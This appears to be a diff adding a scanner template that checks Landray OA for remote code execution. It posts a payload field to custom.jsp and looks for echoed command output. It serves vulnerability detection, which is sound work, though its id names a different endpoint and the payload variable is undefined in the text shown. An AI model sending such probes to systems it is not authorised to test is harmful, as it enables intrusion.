@@ -1,0 +1,33 @@
+id: landray-oa-sysSearchMain-editParam-rce
+info:
+  name: Landray-OA - Remote code Execution
+  severity: critical
+  tags:
+  - landray
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Test: echo {{randstr}}
+
+
+    var={{payload}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'Execute:'
+    - '{{randstr}}'
+  - type: status
+    status:
+    - 200
